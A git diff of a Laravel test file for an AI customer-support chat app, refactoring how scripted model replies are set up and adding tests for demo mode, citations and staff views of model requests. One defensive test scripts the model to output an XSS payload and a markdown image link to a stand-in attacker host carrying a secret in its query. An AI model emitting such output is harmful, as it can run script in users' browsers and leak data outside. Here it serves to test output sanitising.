@@ -42,6 +42,15 @@ class PagesTest extends TestCase
         }
     }
 
+    public function test_the_demo_says_that_it_is_one(): void
+    {
+        config(['app.demo' => true]);
+        $this->get('/login')->assertDontSee('No API key is set');
+
+        config(['ai.providers.openrouter.key' => null]);
+        $this->get('/login')->assertSee('No API key is set');
+    }
+
     public function test_login(): void
     {
         $user = User::factory()->create();
@@ -91,7 +100,7 @@ class PagesTest extends TestCase
 
     public function test_a_tab_keeps_its_conversation(): void
     {
-        $this->scriptModel([[self::say('Which one?')], [self::say('Hello.')], [self::say('Done.')]]);
+        $this->modelReplies(self::say('Which one?'), self::say('Hello.'), self::say('Done.'));
         $user = User::factory()->create();
         $first = Livewire::actingAs($user)->test(Chat::class)->set('text', 'Refund a kettle')->call('send');
         $second = Livewire::actingAs($user)->test(Chat::class)->assertSee('Which one?')
@@ -105,7 +114,7 @@ class PagesTest extends TestCase
 
     public function test_a_chat_is_private(): void
     {
-        $this->scriptModel([[self::say('Your code is 1234.')]]);
+        $this->modelReplies(self::say('Your code is 1234.'));
         $owner = User::factory()->create();
         $chat = Livewire::actingAs($owner)->test(Chat::class)->set('text', 'Hi')->call('send')->assertSee('1234');
 
@@ -119,13 +128,13 @@ class PagesTest extends TestCase
 
     public function test_a_source_mark_does_not_split_the_sentence(): void
     {
-        $cite = fn (string $page) => ['citations' => [
-            ['type' => 'search_result_location', 'source' => "/help/{$page}", 'title' => $page, 'cited_text' => '...'],
-        ]];
-        $this->scriptModel([[
-            self::say('Covered '), self::say('for 3 years') + $cite('warranty'), self::say(', parts too') + $cite('warranty'),
-            self::say(', but not descaling') + $cite('care'), self::say('.'),
-        ]]);
+        self::article('warranty', 'For 3 years, parts too.', axis: 1);
+        self::article('care', 'Descaling is not covered.', axis: 1);
+        self::questionPointsTo(1);
+        $this->modelReplies(
+            self::toolCall('search_help', ['query' => 'warranty']),
+            self::say('Covered for 3 years [warranty], parts too [warranty], but not descaling [care].'),
+        );
 
         Livewire::actingAs(User::factory()->create())->test(Chat::class)
             ->set('text', 'Hi')->call('send')
@@ -134,7 +143,7 @@ class PagesTest extends TestCase
 
     public function test_message_limits(): void
     {
-        $this->scriptModel([[self::say('Hello.')], [self::say('Hello again.')]]);
+        $this->modelReplies(self::say('Hello.'), self::say('Hello again.'));
         config(['assistant.max_messages_per_minute' => 1]);
         Livewire::actingAs(User::factory()->create())->test(Chat::class)
             ->set('text', "\u{A0} ")->call('send')->assertHasErrors('text')
@@ -150,7 +159,7 @@ class PagesTest extends TestCase
 
     public function test_model_output_is_not_html(): void
     {
-        $this->scriptModel([[self::say('<img src=x onerror=alert(1)> ![x](https://evil.example/?q=secret)')]]);
+        $this->modelReplies(self::say('<img src=x onerror=alert(1)> ![x](https://evil.example/?q=secret)'));
 
         Livewire::actingAs(User::factory()->create())->test(Chat::class)
             ->set('text', 'Hi')->call('send')
@@ -161,10 +170,7 @@ class PagesTest extends TestCase
     public function test_staff_approve_a_refund(): void
     {
         $order = Order::factory()->create();
-        $this->scriptModel([
-            [self::refundCall($order->number, 'SCALE')],
-            [self::say('Sent for review.')],
-        ]);
+        $this->modelReplies(self::refundCall($order->number, 'SCALE'), self::say('Sent for review.'));
         Livewire::actingAs($order->user)->test(Chat::class)->set('text', 'My scale is broken')->call('send')
             ->assertSee('Waiting for review')->assertSeeHtml('wire:poll');
 
@@ -202,12 +208,20 @@ class PagesTest extends TestCase
         ]);
         $reply = $conversation->messages()->create(['role' => 'assistant', 'status' => 'working']);
         $reply->toolCalls()->create([
-            'name' => 'list_orders', 'input' => ['limit' => 5], 'output' => [], 'is_error' => false, 'duration_ms' => 12,
+            'name' => 'get_order', 'input' => ['order_number' => 'NB-1'], 'output' => [], 'is_error' => false, 'duration_ms' => 12,
+        ]);
+        $reply->modelRequests()->create([
+            'provider' => 'openrouter', 'model' => 'mistralai/mistral-5-flash', 'stop_reason' => 'error', 'error' => 'Overloaded.', 'duration_ms' => 34,
+        ]);
+        $reply->modelRequests()->create([
+            'provider' => 'replicate', 'model' => 'openai/gpt-5.6-luna', 'stop_reason' => 'stop', 'cost_microusd' => 1600, 'duration_ms' => 56,
         ]);
 
         $page = $this->actingAs(User::factory()->staff()->create())->get("/staff/conversations/{$conversation->id}")
             ->assertHeader('Cache-Control', 'no-store, private')
-            ->assertSee('Where is it?')->assertSee('list_orders')->assertSee('12 ms')->assertSee('Wants a <b>person</b>');
+            ->assertSeeText('1 × mistralai/mistral-5-flash, 1 × openai/gpt-5.6-luna, 0.1 s, $0.0016')
+            ->assertSeeText('openrouter Overloaded. 34 ms')->assertDontSee('56 ms')
+            ->assertSee('Where is it?')->assertSee('get_order')->assertSee('12 ms')->assertSee('Wants a <b>person</b>');
         $this->assertSame(1, substr_count((string) $page->getContent(), 'whitespace-pre-line'), 'an unfinished answer is an empty bubble');
 
         foreach (['abc', '99999999999999999999'] as $id) {
